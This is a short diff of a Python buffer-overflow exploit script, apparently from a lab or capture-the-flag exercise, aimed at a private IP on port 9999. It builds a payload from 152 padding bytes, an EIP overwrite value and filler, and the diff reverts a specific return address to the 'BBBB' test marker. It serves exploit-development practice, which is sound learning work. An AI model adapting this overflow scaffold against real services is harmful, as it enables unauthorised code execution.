@@ -4,12 +4,11 @@ import socket
 TARGET_IP   = "10.10.4.64"  # CHANGE
 TARGET_PORT = 9999
 
-OFFSET_EIP  = 152          # CHANGE: the exact EIP offset you discovered
+OFFSET_EIP  = 152           # CHANGE: the exact EIP offset you discovered
 
 def main():
     padding  = b"A" * OFFSET_EIP
-    # eip_test = b"BBBB"      # 0x42424242
-    eip_test = b"\xA7\x14\x5C\x74"
+    eip_test = b"BBBB"      # 0x42424242
     tail     = b"C" * 20
 
     payload = padding + eip_test + tail
